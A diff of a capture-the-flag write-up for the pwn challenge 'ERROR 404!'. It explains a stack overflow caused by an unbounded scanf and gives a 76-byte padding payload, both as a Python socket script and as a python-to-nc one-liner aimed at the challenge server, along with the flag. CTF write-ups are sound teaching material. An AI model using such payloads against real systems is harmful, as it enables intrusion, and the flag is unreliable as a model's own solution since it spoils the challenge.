@@ -1,71 +1,49 @@
-# ERROR 404! — writeup
+# ERROR 404! - pwn
 
-**Category:** pwn  
-**Challenge:** ERROR 404!  
 **Service:** `34.100.195.217:5001`
+**Flag:** `Shaastra{th3_c4k3_w4s_4_l13_but_th3_0v3rfl0w_w4s_r34l}`
 
-## Flag
+## What it does
 
-```text
-Shaastra{th3_c4k3_w4s_4_l13_but_th3_0v3rfl0w_w4s_r34l}
-```
-
-## Analysis
-
-The binary asks for a username and then checks a global access value. The important logic is:
+Asks for a username, then checks a local `access_level` that starts at 0 and
+needs to be `0x539` to print the flag. Decompiled it's basically:
 
 ```c
-char buffer[?];
-int access_level = 0;
-
+char buffer[0x4c];
+int  access_level = 0;
 printf("Enter your username: ");
-scanf("%s", buffer);
-
-if (access_level == 0x539) {
-    // open flag.txt and print it
-}
+scanf("%s", buffer);          // no bound
+if (access_level == 0x539) { /* print flag.txt */ }
 ```
 
-The username is read with `%s`, which has no length limit. This allows the input to overwrite data stored after the username buffer on the stack.
+`scanf("%s", ...)` with no width is the bug - I can run off the end of `buffer`
+and straight into `access_level`.
 
-The disassembly shows the relevant stack locations:
+## Offset
 
-```text
-buffer:       rbp - 0x50
-access_level: rbp - 0x04
+From the disassembly:
+
+```
+buffer        rbp-0x50
+access_level  rbp-0x04
 ```
 
-The distance between them is:
+so the gap is `0x50 - 0x04 = 0x4c = 76` bytes. After 76 bytes of filler, the next
+4 bytes land on `access_level`. I need `0x539` (`1337`), little-endian:
 
-```text
-0x50 - 0x04 = 0x4c = 76 bytes
 ```
-
-The required access value is `0x539`, or `1337` in decimal. On x86-64, the integer is written in little-endian order:
-
-```text
 0x539 -> 39 05 00 00
 ```
 
 ## Exploit
 
-Send 76 padding bytes followed by the four-byte value `0x539`:
+76 padding bytes + `\x39\x05\x00\x00`. The trailing newline's NUL lands *after*
+the integer, so it doesn't clobber the value:
 
-```python
-import socket
-import struct
-
-s = socket.create_connection(("34.100.195.217", 5001))
-s.recv(4096)
-
-payload = b"A" * 76
-payload += struct.pack("<I", 0x539)
-payload += b"\n"
-
-s.sendall(payload)
-print(s.recv(4096).decode())
+```bash
+python3 -c 'import sys;sys.stdout.buffer.write(b"A"*76+b"\x39\x05\x00\x00\n")' \
+  | nc 34.100.195.217 5001
 ```
 
-The terminating newline is safe because the null byte written after the payload does not overwrite `access_level`; the value at the target remains `1337`.
-
-The service then accepts the forged access level and prints the flag.
+Scripted in [`solve.py`](solve.py). The service accepts the forged level and
+prints `Shaastra{th3_c4k3_w4s_4_l13_but_th3_0v3rfl0w_w4s_r34l}`.
